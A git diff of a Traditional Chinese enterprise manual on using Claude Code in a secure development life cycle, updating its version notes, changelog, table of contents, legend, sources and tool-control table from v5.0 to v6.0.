@@ -8,10 +8,10 @@ categories = ['教學']
 
 # Claude Code SSDLC（AI 軟體開發生命週期）教學手冊
 
-> **版本**：v5.0 ｜ **日期**：2026-11-16 ｜ **查證基準**：Claude Code v2.1.325（2026-11-13 官方 changelog）、本機實測 v2.1.325
+> **版本**：v6.0 ｜ **日期**：2026-12-24 ｜ **查證基準**：Claude Code v2.1.357（2026-12-23 發布）、本機實測 v2.1.357
 > **適用對象**：資深工程師／架構師／技術主管／DevOps／資安工程師／AI 導入負責人
 > **定位**：企業標準技術白皮書。以 SSDLC（Secure Software Development Life Cycle）各階段為主軸，說明如何把 Claude Code 落地到需求、設計、開發、審查、測試、CI/CD、部署與維運，並在每一個階段設下「安全閘門」與「人工審查點」。
-> **變更紀錄**：v2.0 — 全面更新至當時版本；v2.1 — 修正巢狀程式碼區塊與 frontmatter；v3.0 — 依官方文件校訂 Agentic Loop、Headless、Remote Control、排程、Output Styles、GitLab CI/CD；**v4.0 — 全面重寫**：重新規劃為 4 部 24 章＋附錄 A–F；依 v2.1.296 官方文件更正 32 項過時或錯誤內容（見[附錄 E](#附錄-ev40-修正紀錄)）；每章新增「本章審查與驗證清單」；所有可離線執行的設定檔、hook 腳本、CI workflow 均實際執行驗證（見[附錄 F](#附錄-f驗證紀錄與待驗證項目)）；**v5.0 — 同步 v2.1.297～325**：`-p` 一律從 Manual 開始、沙箱不再預設自動核准、排程執行 skill 先詢問等「預設值反轉」，新增 `denyInsteadOfPrompting`、`blockWritesOutsideWorkingDirectories`、Fable 5.2、Code Mode、MCP tasks、`engines`、Code Review 審查等級；以真實 `claude -p` session 驗證 hook 與 `onFailure`，並修正 Windows 上 hook 輸出亂碼的問題；更正 10 項（見[附錄 G](#附錄-gv50-修正紀錄與驗證)）。
+> **變更紀錄**：v2.0 — 全面更新至當時版本；v2.1 — 修正巢狀程式碼區塊與 frontmatter；v3.0 — 依官方文件校訂 Agentic Loop、Headless、Remote Control、排程、Output Styles、GitLab CI/CD；**v4.0 — 全面重寫**：重新規劃為 4 部 24 章＋附錄 A–F；依 v2.1.296 官方文件更正 32 項過時或錯誤內容（見[附錄 E](#附錄-ev40-修正紀錄)）；每章新增「本章審查與驗證清單」；所有可離線執行的設定檔、hook 腳本、CI workflow 均實際執行驗證（見[附錄 F](#附錄-f驗證紀錄與待驗證項目)）；**v5.0 — 同步 v2.1.297～325**：`-p` 一律從 Manual 開始、沙箱不再預設自動核准、排程執行 skill 先詢問等「預設值反轉」，新增 `denyInsteadOfPrompting`、`blockWritesOutsideWorkingDirectories`、Fable 5.2、Code Mode、MCP tasks、`engines`、Code Review 審查等級；以真實 `claude -p` session 驗證 hook 與 `onFailure`，並修正 Windows 上 hook 輸出亂碼的問題；更正 10 項（見[附錄 G](#附錄-gv50-修正紀錄與驗證)）；**v6.0 — 同步 v2.1.326～357**：Opus 5.6／Sonnet 5.6、沙箱預設隱藏憑證、`xargs` 不再被 allow 規則涵蓋、auto mode 不採信 skill／agent hook 的核准、hook 新事件、Claude Ship（PR Steward、Claude Approvals）、`/ship`、eval-builder、Claude Security 與 security-guidance plugin；新增 OWASP〈Secure Coding with AI〉對照與可執行的 PR 風險檢查腳本；更正項目與實測見[附錄 H](#附錄-hv60-修正紀錄與驗證)。
 
 ---
 
@@ -37,6 +37,7 @@ categories = ['教學']
       - [1.5.1 模型別名](#151-模型別名)
       - [1.5.2 Effort（推理力度）](#152-effort推理力度)
       - [1.5.3 v5.0 新增：Fable 5.2、Code Mode 與 Advisor 的 SSDLC 定位](#153-v50-新增fable-52code-mode-與-advisor-的-ssdlc-定位)
+      - [1.5.4 v6.0 新增：升級到 Opus 5.6／Sonnet 5.6 前要檢查的事](#154-v60-新增升級到-opus-56sonnet-56-前要檢查的事)
     - [1.6 Claude Code 在 SSDLC 的角色定位【建議】](#16-claude-code-在-ssdlc-的角色定位建議)
     - [1.7 本章審查與驗證清單](#17-本章審查與驗證清單)
   - [第 2 章：AI 時代的 SSDLC 框架](#第-2-章ai-時代的-ssdlc-框架)
@@ -45,6 +46,7 @@ categories = ['教學']
       - [範例：用 SSDF 任務編號當作 PR 的證據標籤](#範例用-ssdf-任務編號當作-pr-的證據標籤)
       - [SSDF 1.2 的狀態（2026-11 查證）](#ssdf-12-的狀態2026-11-查證)
     - [2.3 對照框架二：OWASP LLM 與 Agentic Top 10【建議】](#23-對照框架二owasp-llm-與-agentic-top-10建議)
+      - [2.3.1 v6.0 新增：把 OWASP〈Secure Coding with AI〉變成可檢查的控制](#231-v60-新增把-owaspsecure-coding-with-ai變成可檢查的控制)
     - [2.4 對照框架三：供應鏈與 SLSA【建議】](#24-對照框架三供應鏈與-slsa建議)
     - [2.5 閘門模型：G1–G4 與 AI 證據【建議】](#25-閘門模型g1g4-與-ai-證據建議)
     - [2.6 人機責任五原則【建議】](#26-人機責任五原則建議)
@@ -56,9 +58,11 @@ categories = ['教學']
       - [3.1.1 安裝後驗證 🧪](#311-安裝後驗證-)
       - [3.1.2 版本控管【官方／建議】](#312-版本控管官方建議)
       - [3.1.3 v5.0 新增：版本基準 2.1.325 與升級前檢核](#313-v50-新增版本基準-21325-與升級前檢核)
+      - [3.1.4 v6.0 新增：版本基準 2.1.357 與升級前檢核](#314-v60-新增版本基準-21357-與升級前檢核)
     - [3.2 認證方式【官方】](#32-認證方式官方)
     - [3.3 企業網路環境【官方】](#33-企業網路環境官方)
       - [3.3.1 v5.0 新增：Proxy 與登入憑證的兩個新規則](#331-v50-新增proxy-與登入憑證的兩個新規則)
+      - [3.3.2 v6.0 新增：憑證、proxy 路徑與帳號的變更](#332-v60-新增憑證proxy-路徑與帳號的變更)
     - [3.4 資料流與保留：導入前必須回答的五個問題【官方／建議】](#34-資料流與保留導入前必須回答的五個問題官方建議)
     - [3.5 Workspace 初始化【官方／建議】](#35-workspace-初始化官方建議)
     - [3.6 疑難排解【官方】](#36-疑難排解官方)
@@ -73,21 +77,28 @@ categories = ['教學']
     - [4.5 CLAUDE.md：寫什麼、不寫什麼【官方】](#45-claudemd寫什麼不寫什麼官方)
       - [4.5.1 SSDLC 專案的 CLAUDE.md 範本【建議】](#451-ssdlc-專案的-claudemd-範本建議)
       - [4.5.2 匯入、AGENTS.md 與載入順序【官方】](#452-匯入agentsmd-與載入順序官方)
+      - [4.5.3 v6.0 新增：指示檔的健檢與三個靜默失效](#453-v60-新增指示檔的健檢與三個靜默失效)
     - [4.6 rules/：路徑限定規則【官方】](#46-rules路徑限定規則官方)
     - [4.7 用 CODEOWNERS 保護 .claude/【建議】](#47-用-codeowners-保護-claude建議)
+      - [4.7.1 v6.0 新增：信任對話框不再替你列出 hooks](#471-v60-新增信任對話框不再替你列出-hooks)
     - [4.8 本章審查與驗證清單](#48-本章審查與驗證清單)
   - [第 5 章：權限、沙箱與安全邊界](#第-5-章權限沙箱與安全邊界)
     - [5.1 縱深防禦模型【建議】](#51-縱深防禦模型建議)
     - [5.2 六種權限模式【官方】](#52-六種權限模式官方)
       - [5.2.1 起始模式：v2.1.283 起的重大改變【官方】](#521-起始模式v21283-起的重大改變官方)
       - [5.2.2 v5.0 更正：`-p` 與 Agent SDK 一律從 Manual 開始](#522-v50-更正-p-與-agent-sdk-一律從-manual-開始)
+      - [5.2.3 v6.0 更正：`acceptEdits` 不再自動執行 `mv`](#523-v60-更正acceptedits-不再自動執行-mv)
+      - [5.2.4 v6.0 新增：2027-02-16 前必須完成的 auto／plan 準備](#524-v60-新增2027-02-16-前必須完成的-autoplan-準備)
     - [5.3 auto mode 的分類器【官方】](#53-auto-mode-的分類器官方)
+      - [5.3.1 v6.0 新增：auto mode 的信任範圍與預設允許的動作](#531-v60-新增auto-mode-的信任範圍與預設允許的動作)
     - [5.4 權限規則語法【官方】](#54-權限規則語法官方)
       - [5.4.1 Bash 規則的三個限制（必讀）【官方】](#541-bash-規則的三個限制必讀官方)
+      - [5.4.2 v6.0 新增：`xargs`、shell 語法與 MCP 參數規則](#542-v60-新增xargsshell-語法與-mcp-參數規則)
     - [5.5 任何模式都不會自動核准的動作【官方】](#55-任何模式都不會自動核准的動作官方)
     - [5.6 沙箱：把 Bash 關進作業系統層的籠子【官方】](#56-沙箱把-bash-關進作業系統層的籠子官方)
       - [5.6.1 範例：開發機沙箱設定（user 或 managed 層）🧪](#561-範例開發機沙箱設定user-或-managed-層)
       - [5.6.2 v5.0 更正：開啟沙箱不再自動核准 Bash](#562-v50-更正開啟沙箱不再自動核准-bash)
+      - [5.6.3 v6.0 新增：預設隱藏的憑證，以及它沒有保護的部分](#563-v60-新增預設隱藏的憑證以及它沒有保護的部分)
     - [5.7 Checkpoint 與 `/rewind`：能復原什麼、不能復原什麼【官方】](#57-checkpoint-與-rewind能復原什麼不能復原什麼官方)
     - [5.8 Prompt Injection：把外部內容當成不可信輸入【建議】](#58-prompt-injection把外部內容當成不可信輸入建議)
       - [5.8.1 範例：在 CI 檢查隱藏 Unicode 🧪](#581-範例在-ci-檢查隱藏-unicode-)
@@ -103,6 +114,7 @@ categories = ['教學']
     - [6.5 範本三：有副作用的 Skill（發佈說明草稿）【建議】](#65-範本三有副作用的-skill發佈說明草稿建議)
     - [6.6 內建 Skills 與 SSDLC 用途【官方】](#66-內建-skills-與-ssdlc-用途官方)
       - [6.6.1 v5.0 新增：讓 `verify` skill 在每次 commit 前執行（G3 證據）](#661-v50-新增讓-verify-skill-在每次-commit-前執行g3-證據)
+      - [6.6.2 v6.0 新增：Skill 的載入、參數與排程變更](#662-v60-新增skill-的載入參數與排程變更)
     - [6.7 Skill 的測試與維護【建議】](#67-skill-的測試與維護建議)
     - [6.8 Output Styles：改變「怎麼回答」【官方】](#68-output-styles改變怎麼回答官方)
     - [6.9 本章審查與驗證清單](#69-本章審查與驗證清單)
@@ -113,6 +125,7 @@ categories = ['教學']
       - [7.3.1 範本：code-reviewer 🧪](#731-範本code-reviewer-)
     - [7.4 委派方式與模型解析【官方】](#74-委派方式與模型解析官方)
       - [7.4.1 v5.0 新增：fork 預設、effort 繼承與 subagent 輸出掃描](#741-v50-新增fork-預設effort-繼承與-subagent-輸出掃描)
+      - [7.4.2 v6.0 新增：平行上限提高後的成本與品質控制](#742-v60-新增平行上限提高後的成本與品質控制)
     - [7.5 平行化的五種方式比較【官方】](#75-平行化的五種方式比較官方)
     - [7.6 Agent Teams【官方】](#76-agent-teams官方)
       - [7.6.1 範例：以 hook 強制「任務完成必須附測試證據」🧪](#761-範例以-hook-強制任務完成必須附測試證據)
@@ -122,9 +135,11 @@ categories = ['教學']
     - [8.1 為什麼 Hooks 是 SSDLC 的核心【官方】](#81-為什麼-hooks-是-ssdlc-的核心官方)
     - [8.2 事件總覽（SSDLC 常用）【官方】](#82-事件總覽ssdlc-常用官方)
     - [8.3 設定結構與退出碼語意【官方】](#83-設定結構與退出碼語意官方)
+      - [8.3.1 v6.0 新增：把權限規則寫進 matcher，是最常見的靜默失效](#831-v60-新增把權限規則寫進-matcher是最常見的靜默失效)
     - [8.4 Fail-closed 設計：安全 hook 壞掉時不能放行【官方／建議】](#84-fail-closed-設計安全-hook-壞掉時不能放行官方建議)
       - [8.4.1 v5.0 實測：`onFailure: "block"` 在真實 session 中的行為](#841-v50-實測onfailure-block-在真實-session-中的行為)
     - [8.5 範本一：Bash 守門員 `guard_bash.py` 🧪](#85-範本一bash-守門員-guard_bashpy-)
+      - [8.5.1 v6.0 更正：守門 hook 要涵蓋 PowerShell 與批次刪除](#851-v60-更正守門-hook-要涵蓋-powershell-與批次刪除)
     - [8.6 範本二：機密寫入守門員 `guard_secrets.py` 🧪](#86-範本二機密寫入守門員-guard_secretspy-)
     - [8.7 範本三：稽核紀錄 `audit_log.py` 與範本四：測試證據閘門 `require_test_evidence.py` 🧪](#87-範本三稽核紀錄-audit_logpy-與範本四測試證據閘門-require_test_evidencepy-)
     - [8.8 測試你的 hook：假 stdin 測試法 🧪](#88-測試你的-hook假-stdin-測試法-)
@@ -132,6 +147,7 @@ categories = ['教學']
       - [8.8.2 v5.0 更正：Windows 上 hook 的輸出必須是 UTF-8](#882-v50-更正windows-上-hook-的輸出必須是-utf-8)
     - [8.9 Hook 治理【官方】](#89-hook-治理官方)
       - [8.9.1 v5.0 新增：v2.1.299～325 的 hook 行為變更](#891-v50-新增v21299325-的-hook-行為變更)
+      - [8.9.2 v6.0 新增：v2.1.326～357 的 hook 變更與 `PreSkillShellCommand`](#892-v60-新增v21326357-的-hook-變更與-preskillshellcommand)
     - [8.10 本章審查與驗證清單](#810-本章審查與驗證清單)
   - [第 9 章：MCP 與企業系統整合](#第-9-章mcp-與企業系統整合)
     - [9.1 MCP 在 SSDLC 的定位【官方】](#91-mcp-在-ssdlc-的定位官方)
@@ -140,6 +156,8 @@ categories = ['教學']
     - [9.4 `.mcp.json`：團隊共用設定 🧪【官方】](#94-mcpjson團隊共用設定-官方)
     - [9.5 企業 MCP 治理【官方】](#95-企業-mcp-治理官方)
       - [9.5.1 v5.0 新增：權限規則精確比對與 MCP 允許清單 hook](#951-v50-新增權限規則精確比對與-mcp-允許清單-hook)
+      - [9.5.2 v6.0 新增：MCP 工具定義的釘選與變更偵測](#952-v60-新增mcp-工具定義的釘選與變更偵測)
+      - [9.5.3 v6.0 新增：v2.1.326～357 的 MCP 變更](#953-v60-新增v21326357-的-mcp-變更)
     - [9.6 MCP 風險與對策【建議】](#96-mcp-風險與對策建議)
       - [9.6.1 範例：唯讀資料庫 MCP 的帳號設計 🧪](#961-範例唯讀資料庫-mcp-的帳號設計-)
       - [9.6.2 v5.0 新增：MCP Tasks 與「可重送」標註的風險](#962-v50-新增mcp-tasks-與可重送標註的風險)
@@ -151,13 +169,16 @@ categories = ['教學']
     - [10.4 建立內部 Marketplace 🧪【官方】](#104-建立內部-marketplace-官方)
     - [10.5 Marketplace 治理【官方】](#105-marketplace-治理官方)
       - [10.5.1 v5.0 新增：版本範圍、組織 mod 順序與 marketplace 接管](#1051-v50-新增版本範圍組織-mod-順序與-marketplace-接管)
+      - [10.5.2 v6.0 新增：plugin 導向、自動更新與執行內容檢視](#1052-v60-新增plugin-導向自動更新與執行內容檢視)
     - [10.6 評估社群 Plugin：以 everything-claude-code 為例【建議】](#106-評估社群-plugin以-everything-claude-code-為例建議)
       - [10.6.1 v5.0 新增：ECC 的版本現況與採用策略（2026-11 查證）](#1061-v50-新增ecc-的版本現況與採用策略2026-11-查證)
+      - [10.6.2 v6.0 新增：ECC 版本現況複查（2026-12-24）](#1062-v60-新增ecc-版本現況複查2026-12-24)
     - [10.7 本章審查與驗證清單](#107-本章審查與驗證清單)
   - [第 11 章：Memory 與 Context 工程](#第-11-章memory-與-context-工程)
     - [11.1 Context 是最稀缺的資源【官方】](#111-context-是最稀缺的資源官方)
     - [11.2 兩套記憶系統【官方】](#112-兩套記憶系統官方)
     - [11.3 記憶污染（ASI06）與治理【建議】](#113-記憶污染asi06與治理建議)
+      - [11.3.1 v6.0 新增：記憶裡的「長期授權」](#1131-v60-新增記憶裡的長期授權)
     - [11.4 Context 管理的七個實務【官方／建議】](#114-context-管理的七個實務官方建議)
       - [11.4.1 v5.0 新增：Idle compaction 與未知模型的 context 假設](#1141-v50-新增idle-compaction-與未知模型的-context-假設)
     - [11.5 範例：長任務的外部化狀態檔【建議】](#115-範例長任務的外部化狀態檔建議)
@@ -196,10 +217,16 @@ categories = ['教學']
     - [15.2 AI 審查 ≠ 人工審查【官方／建議】](#152-ai-審查--人工審查官方建議)
     - [15.3 四層審查管線【建議】](#153-四層審查管線建議)
       - [15.3.1 L1：作者端指令【官方】](#1531-l1作者端指令官方)
+      - [15.3.2 v6.0 新增：本機 `/code-review` 的行為變更](#1532-v60-新增本機-code-review-的行為變更)
+      - [15.3.3 v6.0 新增：Claude Ship 三個元件的定位與導入順序](#1533-v60-新增claude-ship-三個元件的定位與導入順序)
+      - [15.3.4 v6.0 新增：Claude Approvals 政策檔——以及為什麼 `seats: 1` 不等於四眼原則](#1534-v60-新增claude-approvals-政策檔以及為什麼-seats-1-不等於四眼原則)
+      - [15.3.5 v6.0 新增：`/ship` 與 `/steward` 的治理風險](#1535-v60-新增ship-與-steward-的治理風險)
     - [15.4 風險分級審查【建議】](#154-風險分級審查建議)
       - [15.4.1 v5.0 新增：Code Review 審查等級與風險分級的對應](#1541-v50-新增code-review-審查等級與風險分級的對應)
     - [15.5 用 REVIEW.md 校準 AI 審查【官方】](#155-用-reviewmd-校準-ai-審查官方)
+      - [15.5.1 v6.0 新增：`REVIEW.md` 的信任規則與 eval-builder](#1551-v60-新增reviewmd-的信任規則與-eval-builder)
     - [15.6 人工審查 AI 產出的檢查清單【建議】](#156-人工審查-ai-產出的檢查清單建議)
+      - [15.6.1 v6.0 新增：用腳本指出審查者最容易漏看的變更 🧪](#1561-v60-新增用腳本指出審查者最容易漏看的變更-)
     - [15.7 處理 AI 審查的誤報【建議】](#157-處理-ai-審查的誤報建議)
     - [15.8 本章審查與驗證清單](#158-本章審查與驗證清單)
   - [第 16 章：測試與安全測試](#第-16-章測試與安全測試)
@@ -207,6 +234,7 @@ categories = ['教學']
     - [16.2 AI 產生測試的三個陷阱【建議】](#162-ai-產生測試的三個陷阱建議)
     - [16.3 用 Mutation Testing 驗證「測試真的有在測」🧪【建議】](#163-用-mutation-testing-驗證測試真的有在測建議)
     - [16.4 安全測試工具鏈與 Claude 的角色【建議】](#164-安全測試工具鏈與-claude-的角色建議)
+      - [16.4.1 v6.0 新增：兩個官方安全 plugin 的定位、限制與驗證](#1641-v60-新增兩個官方安全-plugin-的定位限制與驗證)
     - [16.5 範例：PR 安全閘門 workflow 🧪](#165-範例pr-安全閘門-workflow-)
     - [16.6 範例：讓 Claude 分流 SCA 結果【建議】](#166-範例讓-claude-分流-sca-結果建議)
     - [16.7 本章審查與驗證清單](#167-本章審查與驗證清單)
@@ -222,10 +250,12 @@ categories = ['教學']
       - [17.4.3 排程模式：每週相依弱點分流](#1743-排程模式每週相依弱點分流)
       - [17.4.4 認證方式的選擇](#1744-認證方式的選擇)
       - [17.4.5 v5.0 新增：觸發者檢查、`allowed_bots` 與排程的權限](#1745-v50-新增觸發者檢查allowed_bots-與排程的權限)
+      - [17.4.6 v6.0 新增：唯讀指令含 shell 語法時需要授權](#1746-v60-新增唯讀指令含-shell-語法時需要授權)
     - [17.5 GitLab CI/CD（Beta）🧪【官方】](#175-gitlab-cicdbeta官方)
     - [17.6 CI 中的 Claude：五條紅線【建議】](#176-ci-中的-claude五條紅線建議)
     - [17.7 排程與無人值守自動化的治理【官方／建議】](#177-排程與無人值守自動化的治理官方建議)
       - [17.7.1 v5.0 新增：排程執行 skill 與 `/loop` 的變更](#1771-v50-新增排程執行-skill-與-loop-的變更)
+      - [17.7.2 v6.0 新增：期限變成 30 天後的排程盤點](#1772-v60-新增期限變成-30-天後的排程盤點)
     - [17.8 供應鏈：Claude 的變更與一般變更走同一條建置鏈【建議】](#178-供應鏈claude-的變更與一般變更走同一條建置鏈建議)
     - [17.9 本章審查與驗證清單](#179-本章審查與驗證清單)
   - [第 18 章：部署與發佈管理](#第-18-章部署與發佈管理)
@@ -250,8 +280,10 @@ categories = ['教學']
     - [20.1 治理架構：政策從哪裡來【官方】](#201-治理架構政策從哪裡來官方)
     - [20.2 Managed settings 安全基線範本 🧪【建議】](#202-managed-settings-安全基線範本-建議)
       - [20.2.1 v5.0 新增：基線增補與一項更正](#2021-v50-新增基線增補與一項更正)
+      - [20.2.2 v6.0 新增：治理鍵的收錄狀態與基線增補](#2022-v60-新增治理鍵的收錄狀態與基線增補)
     - [20.3 監控：OpenTelemetry【官方】](#203-監控opentelemetry官方)
       - [20.3.1 v5.0 新增：OTel 新屬性與 `safety_event` 的停用](#2031-v50-新增otel-新屬性與-safety_event-的停用)
+      - [20.3.2 v6.0 新增：OTel 欄位變更與「不看內容也能稽核」](#2032-v60-新增otel-欄位變更與不看內容也能稽核)
     - [20.4 稽核軌跡設計【建議】](#204-稽核軌跡設計建議)
     - [20.5 資料治理與 Surface 對照【官方／建議】](#205-資料治理與-surface-對照官方建議)
     - [20.6 Agent 設定本身是攻擊面【社群／建議】](#206-agent-設定本身是攻擊面社群建議)
@@ -263,6 +295,7 @@ categories = ['教學']
     - [21.3 組織層級的成本治理【官方／建議】](#213-組織層級的成本治理官方建議)
       - [21.3.1 成本儀表板的建議指標](#2131-成本儀表板的建議指標)
       - [21.3.2 v5.0 新增：2026 年 11 月的成本變化](#2132-v50-新增2026-年-11-月的成本變化)
+      - [21.3.3 v6.0 新增：用一條算式估算 Claude Ship 的月成本](#2133-v60-新增用一條算式估算-claude-ship-的月成本)
     - [21.4 效能：讓 Claude 更快完成工作【官方／建議】](#214-效能讓-claude-更快完成工作官方建議)
     - [21.5 本章審查與驗證清單](#215-本章審查與驗證清單)
   - [第 22 章：團隊導入路線圖、成熟度模型與 KPI](#第-22-章團隊導入路線圖成熟度模型與-kpi)
@@ -286,6 +319,7 @@ categories = ['教學']
     - [24.2 驗證金字塔【建議】](#242-驗證金字塔建議)
     - [24.3 各類產出的驗證矩陣【建議】](#243-各類產出的驗證矩陣建議)
     - [24.4 偵測幻覺的十個技巧【建議】](#244-偵測幻覺的十個技巧建議)
+      - [24.4.1 v6.0 新增：用本手冊自己的錯誤練習](#2441-v60-新增用本手冊自己的錯誤練習)
     - [24.5 審查紅旗清單【建議】](#245-審查紅旗清單建議)
     - [24.6 抽樣與審查時間預算【建議】](#246-抽樣與審查時間預算建議)
     - [24.7 本手冊自身的驗證方式](#247-本手冊自身的驗證方式)
@@ -309,12 +343,16 @@ categories = ['教學']
   - [Q16：CI 中的 Claude 顯示成功，但什麼都沒改？](#q16ci-中的-claude-顯示成功但什麼都沒改)
   - [Q17：everything-claude-code 該裝 release 還是追 main？](#q17everything-claude-code-該裝-release-還是追-main)
   - [Q18：Windows 上的 hook 拒絕訊息是亂碼怎麼辦？](#q18windows-上的-hook-拒絕訊息是亂碼怎麼辦)
+  - [Q19：`/code-review` 說沒有發現，我可以直接核准嗎？](#q19code-review-說沒有發現我可以直接核准嗎)
+  - [Q20：升級後，沙箱裡的 `aws`、`gh` 或 `git push` 突然說沒有登入？](#q20升級後沙箱裡的-awsgh-或-git-push-突然說沒有登入)
+  - [Q21：Windows 上已經有守門 hook，為什麼危險指令還是執行了？](#q21windows-上已經有守門-hook為什麼危險指令還是執行了)
+  - [Q22：可以啟用 Claude Approvals 讓 AI 核准低風險 PR 嗎？](#q22可以啟用-claude-approvals-讓-ai-核准低風險-pr-嗎)
 - [附錄 A：快速檢查清單](#附錄-a快速檢查清單)
   - [A.1 環境與政策](#a1-環境與政策)
   - [A.2 專案初始化](#a2-專案初始化)
   - [A.3 各閘門的 AI 證據](#a3-各閘門的-ai-證據)
   - [A.4 CI 中的 Claude](#a4-ci-中的-claude)
-- [附錄 B：指令與旗標速查（查證：v2.1.325 本機 `claude --help`、官方 CLI reference）](#附錄-b指令與旗標速查查證v21325-本機-claude---help官方-cli-reference)
+- [附錄 B：指令與旗標速查（查證：v2.1.357 本機 `claude --help`、官方 CLI reference）](#附錄-b指令與旗標速查查證v21357-本機-claude---help官方-cli-reference)
   - [B.1 互動模式常用指令](#b1-互動模式常用指令)
   - [B.2 快捷鍵](#b2-快捷鍵)
   - [B.3 CLI 旗標（SSDLC 常用）](#b3-cli-旗標ssdlc-常用)
@@ -339,6 +377,12 @@ categories = ['教學']
   - [G.3 v4.0 附錄 F.2 的處理結果](#g3-v40-附錄-f2-的處理結果)
   - [G.4 v5.0 新增的待驗證項目](#g4-v50-新增的待驗證項目)
   - [G.5 格式與連結驗證](#g5-格式與連結驗證)
+- [附錄 H：v6.0 修正紀錄與驗證](#附錄-hv60-修正紀錄與驗證)
+  - [H.1 v5.0 → v6.0 更正](#h1-v50--v60-更正)
+  - [H.2 v6.0 實測紀錄（2026-12-24，Windows 11、Claude Code v2.1.357、Haiku 5.5）](#h2-v60-實測紀錄2026-12-24windows-11claude-code-v21357haiku-55)
+  - [H.3 先前待驗證項目的現況](#h3-先前待驗證項目的現況)
+  - [H.4 v6.0 新增的待驗證項目](#h4-v60-新增的待驗證項目)
+  - [H.5 格式與連結驗證](#h5-格式與連結驗證)
 
 <!-- TOC-AUTO-END -->
 
@@ -387,16 +431,18 @@ categories = ['教學']
 
 | 標示 | 意義 |
 | --- | --- |
-| 【官方】 | 內容來自 code.claude.com 官方文件或官方 changelog，查證日 2026-10-10（v5.0 增補部分為 2026-11-16） |
+| 【官方】 | 內容來自 code.claude.com 官方文件或官方 changelog，查證日 2026-10-10（v5.0 增補部分為 2026-11-16，v6.0 增補部分為 2026-12-24） |
 | 【建議】 | 本手冊依企業實務提出的作法，非官方規定 |
 | 【社群】 | 來自社群專案（如 everything-claude-code），採用前請自行評估 |
 | ✅／❌ | 正確／錯誤做法對照 |
 | 🚨 | 會造成安全事故或治理失效的重點 |
 | ⚠️ | 常見誤解、版本差異 |
-| 🧪 | 本手冊已實際執行驗證的範例（結果見附錄 F、附錄 G） |
+| 🧪 | 本手冊已實際執行驗證的範例（結果見附錄 F、附錄 G、附錄 H） |
 | 🆕 **v5.0 新增**／⚠️ **v5.0 更正** | v5.0（2026-11-16）新增或更正的內容 |
+| 🆕 **v6.0 新增**／⚠️ **v6.0 更正** | v6.0（2026-12-24）新增或更正的內容；同一主題以版本較新者為準 |
+| **未實測** | 只依官方文件撰寫，本手冊沒有環境可以執行（例如雲端服務）；導入前請自行驗證 |
 
-> ⚠️ **版本提醒**：Claude Code 的原生安裝會在背景自動更新，2026 年 9–10 月平均每 1–2 天就有一個新版本。本手冊所有「預設值」「旗標」「事件」以 v2.1.296 為準（v5.0 增補與更正處以 v2.1.325 為準），導入前請先執行 `claude --version` 與 `/status` 確認你環境中的實際行為，並對照官方 changelog：<https://code.claude.com/docs/en/changelog>。
+> ⚠️ **版本提醒**：Claude Code 的原生安裝會在背景自動更新，2026 年第四季平均每 1–2 天就有一個新版本。本手冊的「預設值」「旗標」「事件」以 v2.1.357 為準；標示 v5.0 的段落另於 v2.1.325 查證，並已在 v6.0 複查。導入前請先執行 `claude --version` 與 `/status` 確認你環境中的實際行為，並對照官方 changelog：<https://code.claude.com/docs/en/changelog>。
 
 ### 0.5 本手冊的參考來源
 
@@ -405,7 +451,8 @@ categories = ['教學']
 - Claude Code 官方文件（overview、settings、permissions、hooks、skills、sub-agents、memory、mcp、plugins、headless、github-actions、gitlab-ci-cd、monitoring-usage、changelog）。
 - 數位時代〈`.claude` 資料夾設定指南〉：`.claude/` 七個組成元件的分工觀念（第 4 章）。
 - 同系列〈軟體開發標準程序教學手冊〉：四道閘門（G1–G4）、DoR／DoD、AI 人機責任五原則（第 2 章、第三部）。
-- 社群專案 everything-claude-code（ECC v2.2.3）：「Rules 常駐、Skills 按需、Agents 隔離、Hooks 強制」的分工、fresh-context reviewer、TDD 證據鏈、agent 設定檔本身也是攻擊面（第 6、7、8、15、20 章）。
+- 社群專案 everything-claude-code（ECC v2.2.3；repo 現已更名為 `affaan-m/ECC`）：「Rules 常駐、Skills 按需、Agents 隔離、Hooks 強制」的分工、fresh-context reviewer、TDD 證據鏈、agent 設定檔本身也是攻擊面（第 6、7、8、15、20 章）。
+- 🆕 **v6.0**：OWASP〈Secure Coding with AI Cheat Sheet〉、OpenSSF〈Security-Focused Guide for AI Code Assistant Instructions〉、AWS Security Blog 的 AI coding agent 控制框架（第 2.3.1、4.5.3、15.6.1 節）。
 - OWASP Top 10 for LLM Applications 2025、OWASP Top 10 for Agentic Applications 2026、NIST SP 800-218 SSDF 1.1 與 SP 800-218A、SLSA（第 2、16、17 章）。
 
 完整連結見[附錄 D](#附錄-d參考資料)。
@@ -416,6 +463,7 @@ categories = ['教學']
 | --- | --- | --- | --- |
 | 依本手冊產出的「團隊導入規範」 | 照抄本手冊的預設值，沒有確認自家環境版本 | 先記錄 `claude --version` 與 `/status`，再依版本差異調整 | 抽查規範中 3 個設定鍵，在樣本機實際設定後用 `/status` 確認生效 |
 | 引用本手冊的章節 | 引用「Claude 的預設權限模式是 Manual」等舊版說法 | 以第 5 章為準，並註明查證版本 | 不加任何旗標啟動 `claude`，看狀態列顯示的模式 |
+| 依本手冊設定的版本下限（v6.0） | `requiredMinimumVersion` 設成比 `stable` 通道還新的版本 | 先查 `stable` 目前版本，下限不得高於它（第 3.1.4 節） | `npm view @anthropic-ai/claude-code dist-tags` |
 
 ---
 
@@ -494,7 +542,7 @@ Claude Code 的行動能力來自「工具（tools）」。了解工具類別，
 | --- | --- | --- |
 | 檔案讀取 | `Read`、`Glob`、`Grep` | 用 `Read(...)` deny 規則封鎖 `.env`、金鑰、憑證 |
 | 檔案寫入 | `Edit`、`Write` | 用 `Edit(...)` 規則限制可寫路徑；protected paths 由 Claude Code 內建保護 |
-| 指令執行 | `Bash`（Windows 無 Git Bash 時為 `PowerShell`） | 最高風險；用 allow／ask／deny 規則、沙箱與 `PreToolUse` hook 三層控制 |
+| 指令執行 | `Bash`、`PowerShell`、`Monitor`（背景執行並逐行回報） | 最高風險；用 allow／ask／deny 規則、沙箱與 `PreToolUse` hook 三層控制。⚠️ **v6.0 更正**：Windows 上 `PowerShell` 工具可與 `Bash` 並存，hook 的 matcher 只寫 `Bash` 會漏掉它（第 8.5.1 節） |
 | 網路 | `WebFetch`、`WebSearch` | 依資料分級決定是否允許；`WebFetch(domain:...)` 規則限制網域 |
 | 委派 | `Agent`（subagent） | 子代理繼承或限縮工具；見第 7 章 |
 | 外部系統 | `mcp__<server>__<tool>` | 以 server 為單位允許或拒絕；見第 9 章 |
@@ -521,12 +569,12 @@ Claude Code 的行動能力來自「工具（tools）」。了解工具類別，
 | 從手機繼續本機 session | Remote Control（`claude --remote-control` 或 `/remote-control`） |
